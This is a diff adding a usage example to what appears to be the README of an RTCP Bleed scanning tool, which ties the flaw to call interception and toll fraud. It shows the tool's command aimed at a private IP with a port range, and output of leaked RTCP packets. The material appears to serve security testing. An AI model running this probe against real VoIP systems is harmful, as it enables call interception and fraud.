@@ -32,3 +32,23 @@ toll fraud by redirecting ongoing calls.
 
 More info about the vulnerability: https://www.rtpbleed.com/
 ```
+# Example #
+
+```
+$ python3 rtcpbleed.py -i 192.168.1.1
+[!] Target IP: 192.168.1.1
+[!] Port range: 10001-20001
+[!] Delay between tries: 1 microseconds
+
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+received 64 bytes from target port 10057
+```
